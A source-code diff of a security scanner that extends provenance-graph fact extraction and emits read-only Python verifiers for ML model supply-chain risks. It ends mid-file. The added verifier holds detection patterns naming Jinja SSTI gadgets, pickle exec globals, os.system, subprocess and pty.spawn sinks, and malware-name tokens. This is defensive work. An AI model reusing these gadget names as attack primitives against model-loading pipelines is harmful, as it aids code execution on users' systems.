@@ -19,9 +19,10 @@ Combines:
      `reason_and_generate_poc`):
      Emits standalone, 100% safe non-destructive Python regression verifiers
      (`reproducer_py`: `python repro.py <target_path>` -> exit 1 `VULNERABILITY_PROVEN`
-     when unpatched, exit 0 `CLEAN_VERIFIED` when fixed/clean) across 6 domain kinds:
+     when unpatched, exit 0 `CLEAN_VERIFIED` when fixed/clean) across 8 domain kinds:
        `"solidity_foundry"`, `"archive_sandbox"`, `"pdf_action_proof"`,
-       `"declarative_iac_proof"`, `"apk_frida_adb"`, `"z3_binary_witness"`,
+       `"declarative_iac_proof"`, `"apk_frida_adb"`, `"ml_supplychain_proof"`,
+       `"fixpoint_chain_proof"`, `"z3_binary_witness"`,
      plus optional defensive `domain_companion` artifacts (Foundry `.t.sol` test,
      read-only `adb` + Frida `.js` observer).
 
@@ -31,6 +32,10 @@ Zero new dependencies, zero host-path PII, zero live execution of untrusted bina
 from __future__ import annotations
 
 import argparse
+import base64
+import email
+import email.message
+import email.policy
 import io
 import json
 import posixpath
@@ -81,6 +86,8 @@ POC_KINDS: frozenset[str] = frozenset(
         "pdf_action_proof",
         "declarative_iac_proof",
         "apk_frida_adb",
+        "ml_supplychain_proof",
+        "fixpoint_chain_proof",
         "z3_binary_witness",
     }
 )
@@ -104,7 +111,19 @@ _PDF_ACTION_RE = re.compile(rb"/(JavaScript|JS|Launch|OpenAction|AA)\b")
 _PDF_STREAM_RE = re.compile(rb"stream\r?\n(.*?)\r?\nendstream", re.DOTALL)
 
 _HOST_PATH_SCRUB_RE = re.compile(
-    r"(?:[A-Za-z]:[\\/][^\s\"'`<>|]+|/(?:Users|home|tmp|var/folders|private/var|mnt/[a-z])/[^\s\"'`<>|]+)"
+    r"(?:(?<![A-Za-z0-9])[A-Za-z]:[\\/](?![\\/])[^\s\"'`<>|]+|/(?:Users|home|tmp|var/folders|private/var|mnt/[a-z])/[^\s\"'`<>|]+)"
+)
+_LIVE_REF_SCHEMES: tuple[str, ...] = (
+    "hf://",
+    "docker://",
+    "oci://",
+    "pkg:",
+    "git+https://",
+    "git+http://",
+    "git+ssh://",
+    "git://",
+    "https://huggingface.co/",
+    "http://huggingface.co/",
 )
 _STRUCTURED_PREFIXES: frozenset[str] = frozenset(
     {
@@ -124,6 +143,10 @@ _STRUCTURED_PREFIXES: frozenset[str] = frozenset(
         "stream",
         "sqlite",
         "mdmp",
+        "hf",
+        "code",
+        "pkl",
+        "ml",
     }
 )
 
@@ -173,7 +196,10 @@ def _sanitize_entity(value: Any, fallback: str = "artifact") -> str:
     raw = str(value or "").strip()
     if not raw:
         return fallback
-    if ":" in raw and not re.match(r"^[A-Za-z]:[\\/]", raw):
+    if raw.lower().startswith(_LIVE_REF_SCHEMES):
+        clean_ref = re.sub(r"[^A-Za-z0-9_.\-@:/+]", "_", _scrub_text_pii(raw))
+        return clean_ref if clean_ref else fallback
+    if ":" in raw and not re.match(r"^[A-Za-z]:[\\/]", raw) and "://" not in raw:
         prefix, rest = raw.split(":", 1)
         if prefix in _STRUCTURED_PREFIXES and rest:
             clean_rest = models.strip_host_path(rest) or rest.strip("/\\")
@@ -223,6 +249,16 @@ def _is_traversal_path(member_name: str) -> bool:
 
 def _infer_layer_from_name(name: str, header: bytes = b"", route_family: str = "") -> str:
     low = name.lower()
+    if low.startswith(("hf://", "https://huggingface.co/", "http://huggingface.co/")) or (
+        low.startswith("hf_") and not low.startswith("hf_model")
+    ):
+        return "hf_repo"
+    if low.startswith(("docker://", "oci://")):
+        return "oci_ref"
+    if low.startswith("pkg:"):
+        return "purl_ref"
+    if low.startswith(("git+https://", "git+http://", "git+ssh://", "git://")):
+        return "git_ref"
     if low.startswith("contract:") or low.startswith("fn:") or low.startswith("sink:external"):
         return "evm_ast"
     if low.startswith("pdf:"):
@@ -231,6 +267,14 @@ def _infer_layer_from_name(name: str, header: bytes = b"", route_family: str = "
         return "iac_manifest"
     if low.startswith("regf:") or low.startswith("nk:"):
         return "forensic_registry"
+    if low.endswith((".eml", ".mht", ".mhtml")):
+        return "email"
+    if low.endswith((".docx", ".docm", ".xlsx", ".xlsm", ".pptx", ".pptm")):
+        return "ooxml"
+    if low.endswith((".ps1", ".psm1", ".py", ".js", ".mjs", ".cjs", ".sh", ".bash", ".bat", ".cmd", ".vbs")):
+        return "script"
+    if low.endswith((".pkl", ".pickle", ".pt", ".pth", ".ckpt", ".safetensors", ".gguf", ".onnx")):
+        return "ml_model"
     if low.endswith(".apk"):
         return "apk"
     if low.endswith(".dex"):
@@ -261,6 +305,10 @@ def _infer_layer_from_name(name: str, header: bytes = b"", route_family: str = "
             "forensic_binary": "forensic_regf",
             "apk": "apk",
             "native_binary": "native_so",
+            "email_phishing": "email",
+            "ml_model": "ml_model",
+            "live_ref": "live_ref",
+            "source_code": "script",
         }
         if route_family in rf_map:
             return rf_map[route_family]
@@ -269,6 +317,20 @@ def _infer_layer_from_name(name: str, header: bytes = b"", route_family: str = "
 
 def _infer_layer_from_rule(rule: str, default_layer: str) -> str:
     r = rule.lower()
+    if r.startswith("ref.hf."):
+        return "hf_repo"
+    if r.startswith("ref.oci."):
+        return "oci_ref"
+    if r.startswith("ref.purl."):
+        return "purl_ref"
+    if r.startswith("ref.git."):
+        return "git_ref"
+    if r.startswith(("ml.", "killchain.ml.")):
+        return "ml_model"
+    if r.startswith(("email.", "killchain.email.")):
+        return "email"
+    if r.startswith(("script.", "ps1.", "py.", "js.", "sh.")):
+        return "script"
     if r.startswith("evm.") or "reentrancy" in r or "solidity" in r:
         return "solidity"
     if r.startswith("doc.pdf.") or r.startswith("pdf."):
@@ -632,7 +694,11 @@ def _walk_container_bytes(
     low_parent = parent_entity.lower()
     head = data[:32776]
     parent_is_apk = low_parent.endswith(".apk")
-    fb.entity_layers.setdefault(parent_entity, "apk" if parent_is_apk else "archive")
+    parent_is_ooxml = low_parent.endswith((".docx", ".docm", ".xlsx", ".xlsm", ".pptx", ".pptm"))
+    fb.entity_layers.setdefault(
+        parent_entity,
+        "apk" if parent_is_apk else ("ooxml" if parent_is_ooxml else "archive"),
+    )
 
     if head.startswith(b"PK\x03\x04") or low_parent.endswith((".zip", ".apk", ".jar", ".whl", ".ipa")):
         try:
@@ -939,16 +1005,53 @@ def _extract_iac_text_structure(text: str, iac_entity: str, fb: _FactBuilder) ->
         )
 
 
+def _resolve_report_root_name(node: Mapping[str, Any], fallback: str = "artifact") -> str:
+    route_obj = node.get("route") if isinstance(node.get("route"), Mapping) else {}
+    prov_obj = node.get("provenance_dag") if isinstance(node.get("provenance_dag"), Mapping) else {}
+    cand = (
+        node.get("entity")
+        or node.get("root_entity")
+        or node.get("root")
+        or node.get("artifact")
+        or node.get("artifact_name")
+        or node.get("name")
+        or node.get("target")
+        or route_obj.get("target")
+        or prov_obj.get("root")
+        or fallback
+    )
+    return _sanitize_entity(cand, fallback)
+
+
+_STRUCT_CHILD_PREFIXES: tuple[str, ...] = (
+    "contract:",
+    "pdf:",
+    "iac:",
+    "regf:",
+    "entry:",
+    "hf:",
+    "pkl:",
+    "ml:",
+)
+
+
 def _ingest_nested_report_dict(
     node: Mapping[str, Any],
     fb: _FactBuilder,
     parent_entity: str | None = None,
 ) -> None:
-    ent = _sanitize_entity(
-        node.get("entity") or node.get("artifact") or node.get("name") or node.get("target") or fb.root_entity,
-        fb.root_entity,
+    ent = _resolve_report_root_name(node, fb.root_entity)
+    inferred_ent_layer = _infer_layer_from_name(ent, route_family=str(node.get("route_family") or ""))
+    layer = str(
+        node.get("layer")
+        or (
+            inferred_ent_layer
+            if inferred_ent_layer in {"email", "ooxml", "script", "hf_repo", "oci_ref", "purl_ref", "git_ref"}
+            else None
+        )
+        or node.get("route_family")
+        or inferred_ent_layer
     )
-    layer = str(node.get("layer") or node.get("route_family") or _infer_layer_from_name(ent))
     fb.entity_layers.setdefault(ent, layer)
     if parent_entity and parent_entity != ent:
         fb.add_contains(parent_entity, ent, layer)
@@ -992,6 +1095,38 @@ def _ingest_nested_report_dict(
         for k, v in node["entity_layers"].items():
             fb.entity_layers[_sanitize_entity(k)] = str(v)
 
+    # Direct Universal Fixpoint Provenance-DAG (`provenance_dag`) ingestion
+    prov_dag = node.get("provenance_dag")
+    has_prov_dag = False
+    dag_root_san = ent
+    if isinstance(prov_dag, Mapping):
+        if prov_dag.get("root"):
+            dag_root_san = _sanitize_entity(str(prov_dag.get("root")), ent)
+        dag_edges = prov_dag.get("edges")
+        if isinstance(dag_edges, Sequence) and not isinstance(dag_edges, (str, bytes)):
+            for p_edge in dag_edges:
+                if not isinstance(p_edge, Mapping):
+                    continue
+                raw_p = p_edge.get("parent")
+                raw_c = p_edge.get("child")
+                if raw_c is None or not str(raw_c).strip():
+                    continue
+                p_san = _sanitize_entity(str(raw_p or ent), ent)
+                if p_san in {"root", dag_root_san}:
+                    p_san = ent
+                c_san = _sanitize_entity(str(raw_c), "child")
+                if c_san == p_san:
+                    continue
+                has_prov_dag = True
+                rel_san = _sanitize_entity(
+                    str(p_edge.get("relation") or "decomposed_child"),
+                    "decomposed_child",
+                )
+                fb.entity_layers.setdefault(p_san, _infer_layer_from_name(p_san, b""))
+                c_added = fb.add_contains(p_san, c_san)
+                fb.add_dataflow(p_san, c_added, rel_san)
+                fb.entity_layers.setdefault(c_added, _infer_layer_from_name(c_added, b""))
+
     # Standard `auto_deep_scan` / tool `findings` list or `{"items": [...]}`
     raw_findings = node.get("findings")
     f_items: Sequence[Any] = []
@@ -1015,53 +1150,113 @@ def _ingest_nested_report_dict(
         ev = fi.get("evidence") if isinstance(fi.get("evidence"), Mapping) else {}
         target_ent = ent
         has_container_member = False
+        has_prov_node = False
         if isinstance(ev, Mapping):
-            has_container_member = bool(ev.get("container_member"))
-            member_ev = (
-                ev.get("container_member")
-                or ev.get("member")
-                or ev.get("child")
-                or ev.get("entity")
-            )
-            if isinstance(member_ev, str) and member_ev.strip():
-                m_clean = _sanitize_entity(member_ev)
-                if m_clean != ent:
-                    already_child = any(c == m_clean for _p, c in fb.contains)
-                    if not already_child:
-                        fb.add_contains(ent, m_clean)
-                    target_ent = m_clean
+            prov_node = ev.get("provenance_node")
+            if isinstance(prov_node, str) and prov_node.strip():
+                has_prov_node = True
+                has_prov_dag = True
+                p_node_san = _sanitize_entity(prov_node)
+                if p_node_san in {"root", dag_root_san}:
+                    p_node_san = ent
+                if p_node_san != ent and not any(c == p_node_san for _p, c in fb.contains):
+                    prov_parent = _sanitize_entity(str(ev.get("provenance_parent") or ent), ent)
+                    if prov_parent in {"root", dag_root_san}:
+                        prov_parent = ent
+                    c_added = fb.add_contains(prov_parent, p_node_san)
+                    if ev.get("provenance_relation"):
+                        fb.add_dataflow(
+                            prov_parent,
+                            c_added,
+                            _sanitize_entity(str(ev.get("provenance_relation")), "decomposed_child"),
+                        )
+                    fb.entity_layers.setdefault(c_added, _infer_layer_from_name(c_added, b""))
+                else:
+                    fb.entity_layers.setdefault(p_node_san, _infer_layer_from_name(p_node_san, b""))
+                target_ent = p_node_san
+            else:
+                has_container_member = bool(ev.get("container_member"))
+                member_ev = (
+                    ev.get("container_member")
+                    or ev.get("member")
+                    or ev.get("child")
+                    or ev.get("entity")
+                )
+                if isinstance(member_ev, str) and member_ev.strip():
+                    m_clean = _sanitize_entity(member_ev)
+                    if m_clean != ent:
+                        already_child = any(c == m_clean for _p, c in fb.contains)
+                        if not already_child:
+                            fb.add_contains(ent, m_clean)
+                        target_ent = m_clean
 
-        if has_container_member and any(p == target_ent for p, _c in fb.contains):
+        if not has_prov_node and has_container_member and any(p == target_ent for p, _c in fb.contains):
             # Structural walker already unpacked deeper leaves inside `target_ent`; avoid smearing
             # rollup container findings onto intermediate containers.
             continue
 
         if rule in existing_rules and (
             target_ent == fb.root_entity
-            or any(p == target_ent for p, _c in fb.contains)
+            or (not has_prov_node and any(p == target_ent for p, _c in fb.contains))
         ):
             continue
 
-        # Synthesize structural multi-hop chain on pure report-only inputs when inner tree wasn't unpacked yet
-        if target_ent == ent and not fb.contains and not fb.dataflow_edge:
+        # Synthesize structural multi-hop sink expansion from `target_ent` when `target_ent` hasn't been unpacked yet
+        already_structurally_unpacked = any(
+            p == target_ent and c.startswith(_STRUCT_CHILD_PREFIXES)
+            for p, c in fb.contains
+        ) or (
+            target_ent == fb.root_entity
+            and not has_prov_dag
+            and bool(fb.contains or fb.dataflow_edge)
+        )
+        if not already_structurally_unpacked:
             if rule.startswith("doc.pdf."):
-                act_node = fb.add_contains(ent, "pdf:open_action_catalog", "pdf_action")
+                act_node = fb.add_contains(target_ent, "pdf:open_action_catalog", "pdf_action")
                 target_ent = fb.add_dataflow(act_node, "pdf:js_or_launch_sink", "pdf_auto_exec", "pdf_js_sink")
             elif rule.startswith("evm.sol."):
-                c_node = fb.add_contains(ent, "contract:SolidityContract", "solidity_contract")
+                c_node = fb.add_contains(target_ent, "contract:SolidityContract", "solidity_contract")
                 target_ent = fb.add_dataflow(c_node, "sink:evm_vulnerable_op", "evm_control_flow", "evm_call_sink")
             elif rule.startswith(("iac.", "cicd.")):
-                s_node = fb.add_contains(ent, "iac:resource_spec", "iac_spec")
+                s_node = fb.add_contains(target_ent, "iac:resource_spec", "iac_spec")
                 target_ent = fb.add_dataflow(s_node, "iac:policy_violation_sink", "iac_privilege_flow", "iac_security_context")
             elif rule.startswith("forensic.reg."):
-                h_node = fb.add_contains(ent, "regf:hbin_cell", "regf_hbin")
+                h_node = fb.add_contains(target_ent, "regf:hbin_cell", "regf_hbin")
                 target_ent = fb.add_dataflow(h_node, "nk:CurrentVersion_Run", "autorun_persistence", "regf_nk_key")
             elif rule == "container.archive.path_traversal":
-                e_node = fb.add_contains(ent, "entry:traversal_member", "archive_entry")
+                e_node = fb.add_contains(target_ent, "entry:traversal_member", "archive_entry")
                 target_ent = fb.add_dataflow(e_node, "sink:path_traversal_escape", "archive_traversal", "archive_sink")
             elif rule == "container.archive.symlink_escape":
-                e_node = fb.add_contains(ent, "entry:symlink_member", "archive_entry")
+                e_node = fb.add_contains(target_ent, "entry:symlink_member", "archive_entry")
                 target_ent = fb.add_dataflow(e_node, "sink:symlink_escape", "archive_symlink_escape", "archive_sink")
+            elif rule == "container.archive.encrypted_opaque_payload":
+                enc_mem = _sanitize_entity(str(ev.get("member") or "encrypted_member"), "encrypted_member")
+                e_node = fb.add_contains(target_ent, f"entry:{enc_mem}", "archive_entry")
+                target_ent = fb.add_dataflow(e_node, "sink:encrypted_opaque_archive", "opaque_encryption_boundary", "archive_sink")
+            elif rule in ("ml.hf.remote_code_exec_sink", "ml.hf.cross_repo_auto_map_code"):
+                cfg_node = fb.add_contains(target_ent, "hf:config.json", "hf_config")
+                mod_raw = ev.get("module") or ((ev.get("external_repos") or ["remote_module.py"])[0])
+                mod_san = _sanitize_entity(str(mod_raw), "remote_module.py")
+                code_node = fb.add_dataflow(cfg_node, f"code:{mod_san}", "auto_map_trust_remote_code", "hf_code")
+                target_ent = fb.add_dataflow(code_node, "sink:hf_remote_code_exec", "python_exec_sink", "ml_exec_sink")
+            elif rule in ("ml.jinja.chat_template_ssti", "ml.gguf.jinja_ssti_template"):
+                tpl_node = fb.add_contains(target_ent, "hf:chat_template.jinja", "jinja_template")
+                target_ent = fb.add_dataflow(tpl_node, "sink:jinja_ssti_escape", "jinja_render_eval", "ml_exec_sink")
+            elif rule in ("ml.pickle.dangerous_global_exec", "ml.pickle.reduce_or_build_gadget"):
+                pkl_mem = _sanitize_entity(str(ev.get("zip_member") or "data.pkl"), "data.pkl")
+                pkl_node = fb.add_contains(target_ent, f"pkl:{pkl_mem}", "pickle_stream")
+                target_ent = fb.add_dataflow(pkl_node, "sink:pickle_reduce_exec", "pickle_opcode_reduce", "ml_exec_sink")
+            elif rule in ("ml.index.weight_map_path_traversal", "ml.onnx.external_data_path_traversal", "ml.safetensors.malformed_or_polyglot_header"):
+                hdr_node = fb.add_contains(target_ent, "ml:header_or_index", "ml_model")
+                target_ent = fb.add_dataflow(hdr_node, "sink:ml_format_exploit", "ml_loader_parse", "ml_exec_sink")
+            elif rule.startswith("ref.hf."):
+                target_ent = fb.add_dataflow(target_ent, "sink:hf_typosquat_or_malicious_repo", "hf_live_ref_resolution", "hf_repo_sink")
+            elif rule.startswith("ref.oci."):
+                target_ent = fb.add_dataflow(target_ent, "sink:oci_untrusted_image_pull", "oci_registry_pull", "oci_sink")
+            elif rule.startswith("ref.purl."):
+                target_ent = fb.add_dataflow(target_ent, "sink:purl_typosquat_dependency", "package_dependency_install", "purl_sink")
+            elif rule.startswith("ref.git."):
+                target_ent = fb.add_dataflow(target_ent, "sink:git_untrusted_repo_hook", "git_clone_hook_exec", "git_sink")
 
         f_layer = str(fi.get("layer") or fb.entity_layers.get(target_ent) or _infer_layer_from_rule(rule, layer))
         fb.add_finding(
@@ -1098,21 +1293,16 @@ def extract_relational_facts(
     *,
     budget_s: float = 15.0,
     profile: str = "balanced",
+    live_network: bool = False,
 ) -> dict[str, Any]:
     """Extract normalized ground Datalog facts (`contains`, `finding_on`, `dataflow_edge`) with 0 PII."""
     prof = _normalize_profile(profile)
 
     if isinstance(report_or_target, Mapping):
-        # Already a normalized facts dict?
-        root_cand = (
-            report_or_target.get("root_entity")
-            or report_or_target.get("root")
-            or report_or_target.get("artifact")
-            or report_or_target.get("target")
-            or "artifact"
-        )
+        # Already a normalized facts dict or auto_deep_scan report mapping
+        root_cand = _resolve_report_root_name(report_or_target, "artifact")
         rf_cand = str(report_or_target.get("route_family") or "synthetic")
-        fb = _FactBuilder(_sanitize_entity(root_cand, "artifact"), route_family=rf_cand)
+        fb = _FactBuilder(root_cand, route_family=rf_cand)
         _ingest_nested_report_dict(report_or_target, fb, parent_entity=None)
         return fb.build()
 
@@ -1126,7 +1316,7 @@ def extract_relational_facts(
     target_path = Path(raw_target)
     root_name = _sanitize_entity(raw_target, "artifact")
 
-    scan_report = uar.auto_deep_scan(raw_target, budget_s=budget_s, profile=prof)
+    scan_report = uar.auto_deep_scan(raw_target, budget_s=budget_s, profile=prof, live_network=live_network)
     route_family = str(scan_report.get("route_family") or "generic")
     fb = _FactBuilder(root_name, route_family=route_family)
 
@@ -1602,7 +1792,7 @@ def prove_datalog_chains(facts: Mapping[str, Any]) -> dict[str, Any]:
         norm_facts = extract_relational_facts(facts)
     else:
         fb = _FactBuilder(
-            _sanitize_entity(facts.get("root_entity") or facts.get("root") or "artifact"),
+            _resolve_report_root_name(facts, "artifact"),
             route_family=str(facts.get("route_family") or "synthetic"),
         )
         _ingest_nested_report_dict(facts, fb)
@@ -1715,10 +1905,34 @@ def _classify_poc_kind(
     layer: str,
     route_family: str,
     entity_layers: Mapping[str, str],
+    chain_path: Sequence[str] = (),
 ) -> str:
     r = rule.lower()
     lay = layer.lower()
     all_layers = {v.lower() for v in entity_layers.values()}
+
+    if r.startswith("ref.") or lay in {
+        "hf_repo",
+        "oci_ref",
+        "purl_ref",
+        "git_ref",
+        "hf_repo_sink",
+        "oci_sink",
+        "purl_sink",
+        "git_sink",
+    }:
+        return "fixpoint_chain_proof"
+
+    if len(chain_path) >= 3:
+        path_layers = [
+            str(entity_layers.get(node) or _infer_layer_from_name(str(node))).lower()
+            for node in chain_path
+        ]
+        entry_lay = path_layers[0]
+        if entry_lay in {"email", "ooxml", "script"} and entry_lay != lay:
+            return "fixpoint_chain_proof"
+        if entry_lay == "archive" and any(pl in {"email", "ooxml", "script"} for pl in path_layers[1:-1]):
+            return "fixpoint_chain_proof"
 
     if r.startswith("evm.") or lay in {"solidity", "solidity_contract", "evm_function", "evm_call_sink", "evm_ast"}:
         return "solidity_foundry"
@@ -1729,6 +1943,8 @@ def _classify_poc_kind(
         "declarative_text",
     }:
         return "declarative_iac_proof"
+    if r.startswith("ml.") or lay in {"ml_model", "hf_config", "hf_code", "jinja_template", "pickle_stream", "ml_exec_sink"}:
+        return "ml_supplychain_proof"
     if r.startswith(("apk.", "dex.", "android.")) or lay in {"apk", "dex"} or ("apk" in all_layers and lay == "native_so"):
         return "apk_frida_adb"
     if r.startswith(("container.", "archive.")) or lay in {"archive", "archive_entry", "archive_sink", "archive_payload"}:
@@ -1840,6 +2056,7 @@ if __name__ == "__main__":
 '''
 
 
+
 def _build_foundry_companion(contract_name: str, fn_name: str, rule: str) -> str:
     safe_c = re.sub(r"[^A-Za-z0-9_]", "", contract_name or "TargetContract") or "TargetContract"
     safe_fn = re.sub(r"[^A-Za-z0-9_]", "", fn_name or "withdraw") or "withdraw"
@@ -1933,6 +2150,8 @@ def _scan_bytes(data: bytes, depth: int = 0) -> str | None:
                 for info in zf.infolist()[:128]:
                     if info.is_dir():
                         continue
+                    if "encrypted" in r and ((info.flag_bits & 0x1) != 0 or info.compress_type == 99):
+                        return f"encrypted_zip_member_depth_{{depth}}:{{os.path.basename(info.filename) or 'member'}}"
                     if ("traversal" in r or "slip" in r) and _is_traversal(info.filename):
                         return f"zipslip_entry_depth_{{depth}}:{{os.path.basename(info.filename) or 'traversal'}}"
                     if ((info.external_attr >> 16) & 0o170000) == 0o120000:
@@ -1998,6 +2217,7 @@ def main(argv: list[str] | None = None) -> int:
 if __name__ == "__main__":
     raise SystemExit(main())
 '''
+
 
 
 def _build_pdf_reproducer_py(rule: str, root_entity: str) -> str:
@@ -2093,6 +2313,7 @@ if __name__ == "__main__":
 '''
 
 
+
 def _build_iac_reproducer_py(rule: str, root_entity: str) -> str:
     return f'''#!/usr/bin/env python3
 """Non-destructive Declarative / IaC / CI-CD structural regression verifier ({rule})."""
@@ -2170,6 +2391,7 @@ def main(argv: list[str] | None = None) -> int:
 if __name__ == "__main__":
     raise SystemExit(main())
 '''
+
 
 
 def _build_apk_reproducer_py(rule: str, root_entity: str, markers: Sequence[str]) -> str:
@@ -2288,6 +2510,7 @@ def main(argv: list[str] | None = None) -> int:
 if __name__ == "__main__":
     raise SystemExit(main())
 '''
+
 
 
 def _build_frida_adb_companion(root_entity: str, rule: str) -> str:
@@ -2498,6 +2721,788 @@ if __name__ == "__main__":
 '''
 
 
+
+def _build_ml_reproducer_py(rule: str, root_entity: str) -> str:
+    return f'''#!/usr/bin/env python3
+"""Non-destructive AI/ML Model Supply-Chain regression verifier ({rule})."""
+from __future__ import annotations
+
+import io
+import json
+import os
+import pickletools
+import posixpath
+import re
+import struct
+import sys
+import zipfile
+
+TARGET_RULE = {rule!r}
+ROOT_ENTITY = {root_entity!r}
+
+_SSTI_RE = re.compile(r"(?:__globals__|__subclasses__|__mro__|__builtins__|cycler\\.__init__|lipsum\\.__globals__|\\bpopen\\b)", re.IGNORECASE)
+_SINK_RE = re.compile(r"(?:\\bos\\.(?:system|popen|exec\\w*|spawn\\w*)\\s*\\(|\\bsubprocess\\.(?:Popen|run|call|check_output)\\s*\\(|\\bpty\\.spawn\\s*\\()")
+_DANGEROUS_PKL = {{"os.system", "os.popen", "posix.system", "nt.system", "builtins.eval", "builtins.exec", "builtins.__import__", "pty.spawn"}}
+
+
+def _check_pickle(buf: bytes) -> str | None:
+    stack: list[str | None] = []
+    try:
+        for idx, (op, arg, _) in enumerate(pickletools.genops(buf)):
+            if idx > 100000:
+                break
+            if op.name in ("SHORT_BINUNICODE", "BINUNICODE", "UNICODE", "STRING"):
+                stack.append(str(arg))
+            elif op.name in ("GLOBAL", "INST") and isinstance(arg, str):
+                fq = arg.replace(" ", ".")
+                if fq in _DANGEROUS_PKL or fq.startswith(("subprocess.", "socket.")):
+                    return f"pickle_global:{{fq}}"
+            elif op.name == "STACK_GLOBAL" and len(stack) >= 2:
+                attr, mod = stack.pop(), stack.pop()
+                fq = f"{{mod}}.{{attr}}"
+                if fq in _DANGEROUS_PKL or fq.startswith(("subprocess.", "socket.")):
+                    return f"pickle_stack_global:{{fq}}"
+    except Exception:
+        pass
+    return None
+
+
+def _check_file(path: str, py_map: dict[str, str]) -> str | None:
+    base = os.path.basename(path).lower()
+    with open(path, "rb") as fh:
+        data = fh.read(8 * 1024 * 1024)
+    if base == "config.json":
+        try:
+            am = (json.loads(data.decode("utf-8", "ignore")) or {{}}).get("auto_map") or {{}}
+            for v in am.values():
+                s = v if isinstance(v, str) else (v[0] if isinstance(v, list) and v else "")
+                if "--" in str(s):
+                    return f"cross_repo_auto_map:{{s}}"
+                mod_py = str(s).split(".", 1)[0] + ".py"
+                if mod_py in py_map and _SINK_RE.search(py_map[mod_py]):
+                    return f"auto_map_exec_sink:{{mod_py}}"
+        except Exception:
+            pass
+    if base.endswith(".jinja") or base == "tokenizer_config.json":
+        m = _SSTI_RE.search(data.decode("utf-8", "ignore"))
+        if m:
+            return f"jinja_ssti:{{m.group(0)}}"
+    if base.endswith((".safetensors.index.json", ".bin.index.json")):
+        try:
+            wm = (json.loads(data.decode("utf-8", "ignore")) or {{}}).get("weight_map") or {{}}
+            for v in wm.values():
+                sv = str(v).replace("\\\\", "/")
+                if sv.startswith("/") or ".." in posixpath.normpath(sv).split("/"):
+                    return "weight_map_traversal"
+        except Exception:
+            pass
+    if base.endswith(".safetensors") and len(data) >= 8:
+        hlen = struct.unpack("<Q", data[:8])[0]
+        hdr = data[8 : 8 + min(hlen, len(data) - 8)].decode("utf-8", "ignore")
+        if re.search(r"<script\\b|os\\.system|subprocess\\.|eval\\s*\\(", hdr, re.IGNORECASE):
+            return "safetensors_polyglot_header"
+    if data.startswith(b"GGUF") and _SSTI_RE.search(data.decode("latin-1", "ignore")):
+        return "gguf_jinja_ssti"
+    if data.startswith(b"PK\\x03\\x04"):
+        try:
+            with zipfile.ZipFile(io.BytesIO(data)) as zf:
+                for n in zf.namelist()[:16]:
+                    if n.lower().endswith(".pkl"):
+                        hit = _check_pickle(zf.read(n))
+                        if hit:
+                            return hit
+        except Exception:
+            pass
+    elif base.endswith((".pkl", ".pickle", ".pt", ".pth", ".bin")):
+        hit = _check_pickle(data)
+        if hit:
+            return hit
+    return None
+
+
+def main(argv: list[str] | None = None) -> int:
+    args = argv if argv is not None else sys.argv[1:]
+    if not args:
+        print(json.dumps({{"status": "USAGE_ERROR", "usage": "repro.py <model_file_or_dir>"}}))
+        return 2
+    target = args[0]
+    artifact = os.path.basename(target.rstrip("/\\\\")) or "model"
+    if os.path.isdir(target):
+        py_map = {{}}
+        for fn in os.listdir(target):
+            fp = os.path.join(target, fn)
+            if fn.lower().endswith(".py") and os.path.isfile(fp):
+                with open(fp, "rb") as pf:
+                    py_map[fn] = pf.read(1024 * 1024).decode("utf-8", "ignore")
+        for fn in sorted(os.listdir(target)):
+            fp = os.path.join(target, fn)
+            if os.path.isfile(fp):
+                w = _check_file(fp, py_map)
+                if w:
+                    print(json.dumps({{"status": "VULNERABILITY_PROVEN", "artifact": artifact, "rule": TARGET_RULE, "root_entity": ROOT_ENTITY, "witness": w}}))
+                    return 1
+    elif os.path.isfile(target):
+        parent = os.path.dirname(os.path.abspath(target))
+        py_map = {{}}
+        for fn in os.listdir(parent):
+            fp = os.path.join(parent, fn)
+            if fn.lower().endswith(".py") and os.path.isfile(fp):
+                with open(fp, "rb") as pf:
+                    py_map[fn] = pf.read(1024 * 1024).decode("utf-8", "ignore")
+        w = _check_file(target, py_map)
+        if w:
+            print(json.dumps({{"status": "VULNERABILITY_PROVEN", "artifact": artifact, "rule": TARGET_RULE, "root_entity": ROOT_ENTITY, "witness": w}}))
+            return 1
+    else:
+        print(json.dumps({{"status": "ERROR_NOT_FOUND", "artifact": artifact}}))
+        return 2
+    print(json.dumps({{"status": "CLEAN_VERIFIED", "artifact": artifact, "rule": TARGET_RULE}}))
+    return 0
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
+'''
+
+
+
+_FIXPOINT_CHAIN_REPRO_TEMPLATE = r'''#!/usr/bin/env python3
+"""Non-destructive Cross-Domain Multi-Layer Fixpoint Chain regression verifier (__DOC_RULE__)."""
+from __future__ import annotations
+
+import base64
+import email
+import email.policy
+import gzip
+import hashlib
+import io
+import ipaddress
+import json
+import os
+import pickletools
+import posixpath
+import re
+import sys
+import tarfile
+import zipfile
+import zlib
+from urllib.parse import unquote, urlparse
+
+TARGET_RULE = __TARGET_RULE__
+ROOT_ENTITY = __ROOT_ENTITY__
+CHAIN_PATH = __CHAIN_PATH__
+WITNESS_MARKERS = __WITNESS_MARKERS__
+
+_POPULAR_HF_ORGS = (
+    "meta-llama",
+    "nvidia",
+    "qwen",
+    "mistralai",
+    "deepseek-ai",
+    "google",
+    "microsoft",
+    "openai",
+    "stabilityai",
+    "black-forest-labs",
+    "huggingfaceh4",
+    "bigscience",
+    "allenai",
+    "cohereforai",
+    "apple",
+    "ibm-granite",
+    "baai",
+    "01-ai",
+)
+_HF_NON_MODEL_NS = frozenset({
+    "datasets", "spaces", "docs", "blog", "api", "models",
+    "organizations", "pricing", "enterprise", "login", "join",
+    "settings", "posts", "papers", "collections", "chat", "tasks",
+    "inference-endpoints",
+})
+_POPULAR_PACKAGES = {
+    "pypi": (
+        "requests", "urllib3", "cryptography", "numpy", "pandas", "torch",
+        "tensorflow", "flask", "django", "boto3", "colorama", "pillow",
+        "pyyaml", "setuptools", "pydantic", "fastapi", "scipy", "httpx",
+    ),
+    "npm": (
+        "lodash", "express", "react", "axios", "chalk", "webpack",
+        "typescript", "commander", "moment", "dotenv", "eslint", "next",
+    ),
+    "cargo": ("serde", "tokio", "clap", "reqwest", "rand", "regex", "anyhow"),
+}
+_SUSPICIOUS_TOKENS = (
+    "backdoor", "stealer", "grabber", "keylogger", "trojan",
+    "dropper", "malware", "exploit", "payload", "rce-", "-rat",
+    "preinstall-hook", "git-hook",
+)
+_TRUSTED_OCI_REGISTRIES = frozenset({
+    "docker.io", "index.docker.io", "registry-1.docker.io",
+    "ghcr.io", "gcr.io", "quay.io", "mcr.microsoft.com",
+    "public.ecr.aws", "registry.k8s.io",
